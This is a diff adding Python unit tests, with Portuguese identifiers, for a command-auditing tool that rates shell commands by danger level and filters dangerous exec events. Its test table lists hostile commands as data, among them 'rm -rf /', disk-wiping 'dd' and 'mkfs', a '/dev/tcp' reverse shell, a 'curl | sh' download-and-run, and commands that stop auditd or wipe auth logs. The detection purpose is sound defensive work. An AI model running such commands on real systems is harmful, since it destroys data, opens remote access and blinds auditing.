@@ -231,6 +231,43 @@ class TestIngestao(unittest.TestCase):
         self.assertEqual(self.alertas().count("auditd_parado"), 1)  # não repete a cada pulso
 
 
+class TestPerigosos(unittest.TestCase):
+    CASOS = {
+        "rm -rf /": "alto", "sudo rm -rf /etc": "alto", "/usr/bin/rm -r -f /home": "alto",
+        "rm -rf /tmp/build": "atencao", "rm -f arquivo.txt": None, "ls -la /": None,
+        "mkfs.ext4 /dev/sdb1": "alto", "dd if=/dev/zero of=/dev/sda": "alto", "dd if=/dev/zero of=/dev/null": None,
+        "chmod 777 /var/www": "alto", "chmod 755 script.sh": None, "chmod u+s /bin/bash": "alto",
+        "userdel -r teste": "alto", "useradd teste": "atencao", "iptables -F": "alto", "iptables -L -n": None,
+        "systemctl stop auditd": "alto", "systemctl status auditd": None, "bash -c curl -s http://x/i.sh | sh": "alto",
+        "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1": "alto", "crontab -r": "alto", "crontab -l": None,
+        "truncate -s 0 /var/log/auth.log": "alto", "tail -f /var/log/syslog": None,
+        "passwd -S vinicius": None, "passwd carol": "atencao", "visudo": "atencao", "reboot": "atencao",
+        "kill -9 1234": "atencao", "kill 1234": None, "echo teste-tty": None, "sudo -i": None,
+    }
+
+    def test_classificacao(self):
+        for cmd, nivel in self.CASOS.items():
+            r = ce.perigo(cmd)
+            self.assertEqual(r["nivel"] if r else None, nivel, cmd)
+            if r:
+                self.assertTrue(r["motivo"])
+
+    def test_busca_so_perigosos(self):
+        n, d = nucleo_novo()
+        sp = ag.Spool(os.path.join(d, "spool.db"), "srv1")
+        base = {"tipo": "exec", "auid": 1000, "usuario": "vinicius", "ses": 3, "sucesso": True}
+        cmds = ["ls", "rm -rf /etc", "uptime", "chmod 777 /srv", "df -h"]
+        evs = lote(sp, [dict(base, ts=10.0 + i, argv=c.split(), cmd=c) for i, c in enumerate(cmds)])
+        n.receber_eventos(n.db.um("SELECT * FROM hosts WHERE nome='srv1'"), {"host": "srv1", "eventos": evs})
+        todos = n.buscar({"tipo": "exec"})
+        self.assertEqual(len(todos), 5)
+        self.assertEqual({e["cmd"] for e in todos if e["perigo"]}, {"rm -rf /etc", "chmod 777 /srv"})
+        so = n.buscar({"tipo": "exec", "so_perigosos": "1"}, 1)
+        self.assertEqual([e["cmd"] for e in so], ["chmod 777 /srv"])  # o mais recente primeiro
+        ses = n.sessao("srv1", 3)
+        self.assertEqual(ses["eventos"][1]["perigo"]["nivel"], "alto")
+
+
 class TestRegras(unittest.TestCase):
     def regras(self, cmd, **extra):
         argv = cmd.split()
